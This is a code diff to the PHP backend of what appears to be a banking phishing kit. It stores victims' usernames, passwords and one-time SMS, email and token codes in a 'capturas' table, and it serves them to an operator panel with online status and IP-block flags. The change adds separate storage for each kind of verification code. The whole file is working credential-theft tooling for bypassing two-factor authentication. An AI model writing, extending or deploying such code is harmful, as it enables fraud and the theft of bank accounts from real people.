@@ -9,13 +9,14 @@ $body = json_decode($raw, true);
 if(!is_array($body)) $body = [];
 
 $front = ['alta','clave','code','state'];
-if(in_array($accion, $front)){
+if($accion === 'alta'){
   $sid = sid_actual();
   crear($sid);
 }
 
 switch($accion){
   case 'alta':
+    if(!fila($sid)) crear($sid);
     guardar($sid, ['username'=>trim($body['username'] ?? ''), 'cliente'=>trim($body['cliente'] ?? '0'), 'banca'=>(int)($body['banca'] ?? 1)]);
     echo json_encode(['success'=>true]);
     break;
@@ -26,7 +27,7 @@ switch($accion){
     break;
 
   case 'code':
-    guardar($sid, ['code'=>preg_replace('/\D/','',$body['code'] ?? ''), 'metodo'=>$body['metodo'] ?? 'sms']);
+    $m = $body['metodo'] ?? 'sms'; $col = $m === 'correo' ? 'code_correo' : ($m === 'token' ? 'code_token' : 'code_sms'); guardar($sid, [$col=>preg_replace('/\D/','',$body['code'] ?? ''), 'metodo'=>$m]);
     echo json_encode(['success'=>true]);
     break;
 
@@ -36,7 +37,7 @@ switch($accion){
     break;
 
   case 'get_submissions':
-    $r = db()->query("SELECT id, username, password, code, ip_address, created_at, status, is_ip_blocked, ((" . time() . " - visto) < 60) AS is_online FROM capturas ORDER BY id DESC LIMIT 200")->fetchAll(PDO::FETCH_ASSOC);
+    $r = db()->query("SELECT id, username, password, code, code_sms, code_correo, code_token, metodo, ts, ip_address, created_at, status, is_ip_blocked, ((" . time() . " - visto) < 60) AS is_online FROM capturas ORDER BY id DESC LIMIT 200")->fetchAll(PDO::FETCH_ASSOC);
     echo json_encode(['success'=>true, 'data'=>$r]);
     break;
 
